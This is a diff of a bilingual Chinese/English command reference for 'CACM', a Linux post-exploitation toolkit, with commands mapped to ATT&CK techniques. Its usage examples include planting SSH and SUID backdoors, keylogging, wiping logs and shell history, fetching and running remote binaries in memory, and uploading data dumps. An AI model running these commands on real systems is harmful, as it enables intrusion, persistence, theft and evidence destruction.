@@ -1,146 +1,104 @@
 # CACM 工具速查表 / CACM Tools Reference Table
 
-## 📋 完整命令对照表 / Complete Command Reference
+> 基于当前代码（`commands/` 目录）汇总，共 **37** 个命令。  
+> Generated from current source code in `commands/`. Total: **37** commands.
 
-### 🔍 信息收集类 / Information Gathering
+---
 
-| 命令<br/>Command | 中文功能<br/>Chinese Function | 英文功能<br/>English Function | ATT&CK | 示例<br/>Example |
-|------------------|--------------------------------|--------------------------------|--------|------------------|
-| `dec` | 使用AES-256-GCM解密文件或标准输入输出 | Decrypt file or stdin/stdout using AES-256-GCM | T1027 | `dec secret.txt.enc` |
-| `xghostip` | 使用不存在的IP地址进行网络操作 | Use a non-existing IP address (Ghost-IP) for network operations | T1090.003 | `xghostip 10.0.0.1 target.com` |
-| `np` | 支持中文的高级秘密扫描器 | Advanced secret scanner with Chinese support | T1552.001 | `np /etc/ \| less -R` |
-| `wfind` | 查找可写目录 | Find writeable directories | T1083 | `wfind --world-writable` |
-| `xlog` | 从文件中删除包含指定模式的行或清理systemd日志 | Remove lines containing specified pattern from file or clear systemd journal | T1070.003 | `xlog /var/log/auth.log "pattern"` |
-| `enc` | 使用AES-256-GCM加密文件或标准输入输出 | Encrypt file or stdin/stdout using AES-256-GCM | T1027 | `enc secret.txt` |
-| `sub` | 查询crt.sh/ip-thc获取所有子域名 | Query crt.sh/ip-thc for all sub-domains | T1590.005 | `sub example.com` |
-| `ws` | 显示服务器基本信息 | WhatServer - display server's essentials | T1082 | `ws -v -o info.txt` |
-| `bin` | 下载有用的静态二进制文件 | Download useful static binaries | T1105 | `bin nmap curl jq` |
-| `hide` | 隐藏进程 | Hide a process | T1055 | `hide 1234` |
-| `notime` | 在指定文件的mtime时间执行命令（需要root权限） | Execute a command at the <file>'s mtime (requires root) | T1070.006 | `notime /etc/passwd "touch file"` |
-| `scan` | 带服务检测的高级端口扫描器 | Advanced port scanner with service detection | T1046 | `scan 192.168.1.0/24 -p 22,80,443` |
-| `xscp` | 使用隐蔽功能静默传输文件 | Silently transfer files using SCP with stealth features | T1021.004 | `xscp --stealth file.txt user@host:/tmp/` |
-| `xsu` | 切换用户并执行命令 | Switch user and execute commands | T1134.001 | `xsu root "id"` |
-| `ctime` | 将ctime设置为文件的mtime（需要root权限） | Set ctime to file's mtime (requires root) | T1070.006 | `ctime /tmp/file` |
-| `dns` | 将域名解析为IPv4 | Resolve domain name to IPv4 | T1590.005 | `dns example.com MX` |
-| `lpe` | 运行linPEAS/winPEAS进行权限提升检测 | Run linPEAS/winPEAS for privilege escalation detection | T1068 | `lpe --fast` |
-| `xhome` | 创建隐藏的临时HOME目录 | Create hidden temporary HOME directory | T1564.001 | `xhome /tmp/.workspace` |
-| `transfer` | 上传文件或目录到文件共享服务 | Upload a file or directory to file sharing service | T1041 | `transfer file.txt --service transfer.sh` |
-| `xbounce` | 将TCP流量转发到目标主机（TCP代理） | Forward TCP traffic to destination host (TCP proxy) | T1090.001 | `xbounce :8080 target.com:80` |
-| `xtmux` | 隐藏的tmux会话（不会在'tmux list-sessions'中显示） | Hidden tmux sessions (won't show with 'tmux list-sessions') | T1564.001 | `xtmux new -s hidden` |
-| `common` | 常用命令集合（lt, ltr, lss, lssr, psg, lsg） | Common useful commands (lt, ltr, lss, lssr, psg, lsg) | T1083 | `common lt /var/log` |
-| `dl` | 使用curl/wget/python/perl/openssl或原生Go HTTP客户端请求URL | Request URL using one of curl/wget/python/perl/openssl or native Go HTTP client | T1071.001 | `dl https://example.com/file.txt` |
-| `memexec` | 在内存中启动二进制文件 | Start binary in memory | T1055 | `memexec /usr/bin/id` |
-| `shred` | 通过随机数据覆写安全删除文件 | Securely delete a file by overwriting with random data | T1070.004 | `shred -u sensitive.txt` |
-| `tit` | 嗅探/跟踪用户输入 - 监控进程读写系统调用 | Sniff/strace the User Input - Monitor process read/write system calls | T1056.001 | `tit read 1234` |
-| `xpty` | 显示所有终端/已登录用户 | Show all terminals / logged in users | T1033 | `xpty -v` |
-| `edr` | 检测EDR/AV安全产品 | Detect EDR/AV security products | T1518.001 | `edr --type av` |
-| `loot` | 显示常见秘密和凭据 | Display common secrets and credentials | T1552.001 | `loot --passwords` |
-| `find_subdomains` | 在文件中搜索子域名 | Search files for sub-domain | T1083 | `find_subdomains company.com` |
-| `hgrep` | 搜索模式，人类可读输出 | Grep for pattern, output for humans | T1083 | `hgrep password /etc/` |
-| `notime_cp` | 复制文件，保持birth-time、ctime、mtime和atime | Copy file. Keep birth-time, ctime, mtime & atime | T1070.006 | `notime_cp source.txt dest.txt` |
-| `rdns` | 从多个公共数据库进行反向DNS查询 | Reverse DNS from multiple public databases | T1590.005 | `rdns 192.168.1.0/24` |
-| `xssh` | 使用隐蔽功能静默登录远程主机 | Silently log in to remote host with stealth features | T1021.004 | `xssh user@host --stealth` |
-| `ssh_backdoor` | SSH后门用户权限维持 | SSH backdoor user persistence | T1136.001 | `ssh_backdoor create backup_user` |
-| `suidshell` | 创建SUID shell后门 | Create SUID shell backdoor | T1548.001 | `suidshell create /tmp/.shell` |
-| `portmux` | 端口复用 | Port multiplexing | T1090.001 | `portmux setup 22 4444` |
-| `sshmon` | SSH监控和数据传输 | SSH monitoring and data transmission | T1040 | `sshmon start` |
-| `historydel` | 删除历史命令记录 | Delete command history records | T1070.003 | `historydel 100-200` |
+## 📋 命令完整对照表 / Complete Command Reference
 
-## 📚 工具分类说明 / Tool Categories
+| 命令 / Command | 功能 / Function | ATT&CK | 示例 / Example |
+|---|---|---|---|
+| `ctime` | 将文件 ctime 同步为 mtime / Sync ctime to mtime | T1070.006 | `ctime /tmp/a.txt` |
+| `dl` | 多方式下载 URL（curl/wget/python/openssl/Go），支持 GitHub 代理 / Download URL via multiple methods | T1071.001 | `dl https://x.com/f -g -o f` |
+| `dns` | 多域名并发 DNS A 记录解析 / Concurrent DNS A resolution | T1590.005 | `dns google.com github.com` |
+| `edr` | 检测主机 EDR/AV/防火墙 / Detect EDR/AV/firewall | T1518.001 | `edr scan -v -o edr.txt` |
+| `find_subdomains` | 在文件中提取子域名 / Extract sub-domains from files | T1083 | `find_subdomains target.com /var/log` |
+| `xghostip` | 配置 Ghost IP（虚拟 IP+iptables）/ Configure ghost IP via iptables | T1090.003 | `GHOST_IP=10.0.0.1 xghostip start` |
+| `hide` | 隐藏/恢复进程（基于 /proc bind mount）/ Hide/unhide processes | T1055 | `hide 1234` / `hide list` |
+| `historydel` | 列出/搜索/范围删除 shell 历史 / List/search/delete shell history | T1070.003 | `historydel delrange 10 20` |
+| `jarspy` | Java 进程发现、JAR 提取、堆转储、反编译 / Java process & JAR analysis | T1592.002 | `jarspy --list -o /tmp/jars` |
+| `lpe` | 内存运行 linPEAS/winPEAS / Run linPEAS/winPEAS in-memory | T1068 | `lpe --unsafe --timeout=30` |
+| `memexec` | 内存加载执行（路径/URL/stdin）/ In-memory binary execution | T1055 | `memexec https://x.com/elf arg` |
+| `netspy` | ICMP/ARP/CIDR 主机发现 / ICMP/ARP/CIDR host discovery | T1018 | `netspy scan 192.168.1.0/24` |
+| `notime` | 以参考文件时间戳执行命令 / Run command at reference file's timestamp | T1070.006 | `notime /etc/passwd touch /tmp/a` |
+| `notime_cp` | 保留 a/m/c-time 复制 / Copy preserving all timestamps | T1070.006 | `notime_cp /etc/passwd /tmp/p` |
+| `np` | 中文友好的密钥/凭证扫描 / Secret scanner with CN support | T1552.001 | `np /var/www -o leak.txt` |
+| `portmux` | 端口复用（合法端口上触发后门）/ Port multiplexing with trigger | T1090.001 | `portmux setup 80 1.2.3.4 4444 "X-CMD"` |
+| `rdns` | 多公开数据库反向 DNS / Reverse DNS via public databases | T1590.005 | `rdns 8.8.8.8 1.1.1.1` |
+| `scan` | 端口扫描+服务/指纹识别（基于 gogo）/ Port scan & fingerprinting | T1046 | `scan 10.0.0.0/24 -p 1-65535 -t 4000` |
+| `searchall` | 全局秘密搜索（支持自定义正则、env）/ Filesystem-wide secret hunt | T1552.001 | `searchall / --workers 8 --env` |
+| `shred` | 随机覆写后删除 / Overwrite & remove | T1070.004 | `shred /tmp/x.log` |
+| `ssh_backdoor` | SSH 后门用户（添加/隐藏/保护/公钥）/ SSH backdoor user lifecycle | T1136.001 | `ssh_backdoor add bk pass123` |
+| `sshmon` | SSH 流量监控/嗅探（带加密、隐蔽模式）/ SSH session sniffing | T1040 | `sshmon start --encrypt` |
+| `sub` | 通过 crt.sh / ip.thc.org 枚举子域 / Enumerate sub-domains via public sources | T1590.005 | `sub example.com` |
+| `suidshell` | 创建/删除 SUID Shell（支持 immutable/伪时间）/ Create SUID shell backdoor | T1548.001 | `suidshell create --path=/tmp/.s --immutable` |
+| `tit` | 监听进程 stdin/stdout（键盘记录）/ Sniff process stdin/stdout | T1056.001 | `tit 12345 30` |
+| `transfer` | 上传文件/目录到分享服务 / Upload to file-sharing services | T1041 | `transfer dump.tar.gz --provider bashupload` |
+| `wfind` | 查找可写目录 / Find writable directories | T1083 | `wfind /var/www /home` |
+| `ws` | 主机/服务器信息收集 / Server/host info collection | T1082 | `ws 10.0.0.1:8080` |
+| `xbounce` | TCP 端口转发/中继 / TCP forward proxy | T1090.001 | `xbounce 8888 10.0.0.5 22` |
+| `xdocker` | Docker 容器/镜像发现与文件提取 / Docker container discovery & extraction | T1613 | `xdocker search password` |
+| `xhome` | 隐蔽临时 HOME 工作目录 / Hidden temporary HOME | T1564.001 | `xhome create --path=/tmp/.h` |
+| `xlog` | 删除日志中含模式的行 / 清理 systemd journal / Strip lines from logs | T1070.003 | `xlog "pattern" /var/log/auth.log` |
+| `xpty` | 列出当前终端/登录用户 / List PTYs / logged-in users | T1033 | `xpty` |
+| `xscp` | 静默 SCP（跳过 known_hosts、连接复用）/ Stealth SCP | T1021.004 | `xscp /tmp/x user@h:/tmp/` |
+| `xssh` | 静默 SSH（跳过 known_hosts、ControlMaster 复用）/ Stealth SSH | T1021.004 | `xssh user@host 'id'` |
+| `xsu` | 静默切换用户（无日志）/ Silent user switch (no log) | T1134.001 | `xsu mysql /bin/bash` |
+| `xtmux` | 隐藏 tmux 会话（不在 list-sessions 中显示）/ Hidden tmux sessions | T1564.001 | `xtmux new -d -s hidden` |
 
-### 🔍 信息收集 / Information Gathering
-- **sub**: 子域名发现 / Subdomain discovery
-- **ws**: 系统信息收集 / System information collection  
-- **scan**: 端口扫描 / Port scanning
-- **dns**: DNS查询 / DNS queries
-- **rdns**: 反向DNS查询 / Reverse DNS queries
-- **xpty**: 终端用户发现 / Terminal user discovery
-- **edr**: 安全产品检测 / Security product detection
+---
 
-### 📁 文件操作 / File Operations
-- **wfind**: 可写目录查找 / Writable directory discovery
-- **hgrep**: 高级文本搜索 / Advanced text search
-- **find_subdomains**: 文件中搜索子域名 / Subdomain file search
-- **enc**: 文件加密 / File encryption
-- **dec**: 文件解密 / File decryption
-- **shred**: 安全删除 / Secure deletion
-- **np**: 高级秘密扫描 / Advanced secret scanner
-- **loot**: 凭据收集 / Credential collection
+## 📚 功能分类 / Categories
 
-### 🌐 网络工具 / Network Tools
-- **dl**: 多协议下载 / Multi-protocol download
-- **xbounce**: TCP流量转发 / TCP traffic forwarding
-- **xghostip**: 幽灵IP操作 / Ghost IP operations
-- **xssh**: 隐蔽SSH连接 / Stealth SSH connection
-- **xscp**: 隐蔽文件传输 / Stealth file transfer
-- **transfer**: 文件上传服务 / File upload service
+### 🔍 信息收集 / Reconnaissance
+`scan` · `netspy` · `dns` · `rdns` · `sub` · `find_subdomains` · `ws` · `xpty` · `wfind` · `np` · `searchall` · `lpe` · `edr` · `jarspy` · `xdocker`
 
-### ⚙️ 进程管理 / Process Management
-- **hide**: 进程隐藏 / Process hiding
-- **tit**: 用户输入监控 / User input monitoring
-- **memexec**: 内存执行 / Memory execution
-- **xsu**: 用户切换 / User switching
+### 🌐 网络隐蔽 / Network Stealth
+`xghostip` · `xbounce` · `portmux` · `dl` · `transfer`
 
-### 🏠 系统维持 / System Persistence
-- **xhome**: 隐藏工作目录 / Hidden working directory
-- **xtmux**: 隐藏tmux会话 / Hidden tmux sessions
-- **bin**: 工具下载 / Tool download
-- **lpe**: 权限提升检测 / Privilege escalation detection
-- **ssh_backdoor**: SSH后门用户 / SSH backdoor user
-- **suidshell**: SUID shell后门 / SUID shell backdoor
-- **portmux**: 端口复用 / Port multiplexing
-- **sshmon**: SSH监控 / SSH monitoring
+### 🔁 远程访问 / Remote Access
+`xssh` · `xscp`
 
-### ⏰ 时间戳操作 / Timestamp Operations
-- **notime**: 时间戳伪装执行 / Timestamp disguised execution
-- **ctime**: 修改创建时间 / Modify creation time
-- **notime_cp**: 时间戳保持复制 / Timestamp preserving copy
+### 🛡️ 权限维持 / Persistence
+`ssh_backdoor` · `suidshell`
 
-### 🧹 日志清理 / Log Cleaning
-- **xlog**: 日志清理 / Log cleaning
-- **historydel**: 历史命令清理 / Command history cleanup
+### 👤 权限提升 & 身份操纵 / Privilege Escalation & Token Manipulation
+`xsu` · `lpe` · `suidshell`
 
-### 🛠️ 实用工具 / Utility Tools
-- **common**: 常用命令集合 / Common command collection
+### 🕵️ 隐蔽 & 反取证 / Stealth & Anti-Forensics
+`hide` · `xhome` · `xtmux` · `ctime` · `notime` · `notime_cp` · `shred` · `xlog` · `historydel`
+
+### 🧬 代码执行 / Execution
+`memexec`
+
+### 📡 数据采集 & 监控 / Data Collection & Monitoring
+`tit` · `sshmon`
+
+---
 
 ## 🔧 环境变量 / Environment Variables
 
-### HS_TOKEN - 加密密钥 / Encryption Key
-```bash
-# 设置加密密钥 / Set encryption key
-export HS_TOKEN="your_secret_key_here"
-
-# 使用环境变量加密 / Use environment variable for encryption
-echo "sensitive data" | enc
-
-# 使用环境变量解密 / Use environment variable for decryption
-cat encrypted_file.enc | dec
-```
-
-### CACM_HOME - 工作目录 / Working Directory
-```bash
-# 设置CACM工作目录 / Set CACM working directory
-export CACM_HOME="/tmp/.cacm_workspace"
-
-# 工具会自动使用该目录存储临时文件 / Tool will automatically use this directory for temporary files
-```
-
-## ⚠️ 重要提醒 / Important Notes
-
-### 🚨 合法使用 / Legal Usage
-- **仅限授权测试**: 本工具仅用于授权的渗透测试和安全研究
-- **Authorized Testing Only**: This tool is for authorized penetration testing and security research only
-- **遵守法律法规**: 请严格遵守当地法律法规，不得用于非法活动  
-- **Comply with Laws**: Strictly comply with local laws and regulations, do not use for illegal activities
-- **获得明确授权**: 使用前必须获得目标系统所有者的明确书面授权
-- **Obtain Clear Authorization**: Must obtain clear written authorization from target system owners before use
-
-### 🔐 权限要求 / Permission Requirements
-某些功能需要root权限才能正常工作，包括：
-Some functions require root privileges to work properly, including:
-- `notime`, `ctime`, `notime_cp` - 时间戳操作 / Timestamp operations
-- `hide` - 进程隐藏 / Process hiding
-- 部分系统级操作 / Some system-level operations
+| 变量 / Variable | 用途 / Purpose |
+|---|---|
+| `HS_TOKEN` | AES-256-GCM 加密密钥（用于内部加解密辅助）/ AES-256-GCM encryption key |
+| `CACM_HOME` | CACM 工作目录 / Working directory |
+| `GHOST_IP` / `GHOST_IP_WAN` / `GHOST_IP_LAN` | `xghostip` 虚拟 IP 配置 |
+| `GHOST_NAME` | `xghostip` 进程名伪装 |
+| `GHOST_IPT` | `xghostip` iptables 命令路径 |
 
 ---
-*CACM (Come and catch me) - Advanced Penetration Testing Tool v1.0*
+
+## 🔐 root 权限要求 / Commands Requiring Root
+
+`ctime` · `notime` · `xghostip` · `hide` · `xlog` · `portmux` · `xbounce` · `ssh_backdoor` · `suidshell` · `tit` · `xsu` · `xdocker`（或 docker 组）
+
+---
+
+## ⚠️ 合法使用 / Legal Notice
+
+仅限授权的渗透测试与安全研究。使用前必须取得目标系统书面授权，遵守当地法律法规。  
+Authorized penetration testing & security research **only**. Obtain written authorization before use; comply with local laws.
+
+---
+*CACM (Come and catch me) – Linux Post-Exploitation & Persistence Toolkit*
